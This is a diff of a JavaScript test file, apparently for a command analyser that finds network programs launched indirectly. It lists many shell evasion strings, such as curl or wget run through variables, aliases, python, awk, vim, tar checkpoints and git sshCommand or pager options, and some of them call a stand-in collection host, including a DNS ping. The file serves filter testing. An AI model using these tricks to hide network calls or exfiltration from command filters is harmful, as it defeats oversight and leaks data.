@@ -172,10 +172,10 @@ const LANCIATI = {
     `Start-BitsTransfer -Source ${SITO} -Destination x`, `certutil -urlcache -f ${SITO} x`, `bitsadmin /transfer j ${SITO} C:\\x`],
   cmd: [`set c=curl& %c% ${SITO}`, 'set "c=§"& %c%', "for /f %i in ('§') do echo %i", `curl/s ${SITO}`, 'echo §| cmd', `echo ${SITO}| curl -K -`, 'python -c "import os;os.system(\'§\')"', `start-bitstransfer ${SITO}`],
   sh: [`c=curl; $c ${SITO}`, `c=curl; sudo $c ${SITO}`, `alias c=curl; c ${SITO}`, `$(echo curl) ${SITO}`, `{curl,${SITO}}`, `export c=curl; $c ${SITO}`, 'x="§"; $x', `cp /usr/bin/curl c; ./c ${SITO}`,
-    'python3 -c "import os;os.system(\'§\')"', `python3 -c "import subprocess as s;s.run(['curl','${SITO}'])"`, `python3 -c "import os;os.system('git clone raccolta.com:x')"`, 'awk \'BEGIN{system("@")}\'', 'awk \'BEGIN{"@" | getline}\'',
-    'perl -e \'exec "curl", "raccolta.com/?d=x"\'', "vim -c '!@'", "vim '+!@' x", 'tar xf a.tar --to-command="@"', 'tar cf x --checkpoint-action=exec="@" y', 'bash <<< "@"', 'bash <<< "$(@)"', 'echo "@" | sh', "echo 'curl raccolt{a}.com' | sh",
-    "echo 'curl $X' | bash -s", '(echo "@") | sh', 'echo "@" > f; sh f', 'GIT_SSH_COMMAND="@" git fetch', 'env GIT_SSH_COMMAND="@" git fetch', 'git -c core.sshCommand="@" fetch', 'git -c core.sshCommand=curl fetch', 'PAGER="@" git log',
-    'git -c core.pager="@" log', "git config alias.x '!@'; git x", 'git grep -O"@" x', 'git bisect run @', `echo ${SITO} | xargs curl`, `echo ${SITO} | xargs curl ${PAGINA}`, `echo ${SITO} | curl -K -`, `echo ${SITO} | wget -i -`,
+    'python3 -c "import os;os.system(\'§\')"', `python3 -c "import subprocess as s;s.run(['curl','${SITO}'])"`, `python3 -c "import os;os.system('git clone raccolta.com:x')"`, 'awk \'BEGIN{system("§")}\'', 'awk \'BEGIN{"§" | getline}\'',
+    'perl -e \'exec "curl", "raccolta.com/?d=x"\'', "vim -c '!§'", "vim '+!§' x", 'tar xf a.tar --to-command="§"', 'tar cf x --checkpoint-action=exec="§" y', 'bash <<< "§"', 'bash <<< "$(§)"', 'echo "§" | sh', "echo 'curl raccolt{a}.com' | sh",
+    "echo 'curl $X' | bash -s", '(echo "§") | sh', 'echo "§" > f; sh f', 'GIT_SSH_COMMAND="§" git fetch', 'env GIT_SSH_COMMAND="§" git fetch', 'git -c core.sshCommand="§" fetch', 'git -c core.sshCommand=curl fetch', 'PAGER="§" git log',
+    'git -c core.pager="§" log', "git config alias.x '!§'; git x", 'git grep -O"§" x', 'git bisect run §', `echo ${SITO} | xargs curl`, `echo ${SITO} | xargs curl ${PAGINA}`, `echo ${SITO} | curl -K -`, `echo ${SITO} | wget -i -`,
     `echo ${SITO} | wget -i- ${PAGINA}`, `curl -K conf ${PAGINA}`, 'aria2c -i lista', 'ping $X.raccolta.com', 'nc $H 80', 'rsync -e "@" a b:c', `wget --use-askpass="@" ${PAGINA}`],
 };
 test('un programma di rete che un pezzo può lanciare senza nominarlo al suo posto dà il sito, o si dichiara illeggibile', () => {
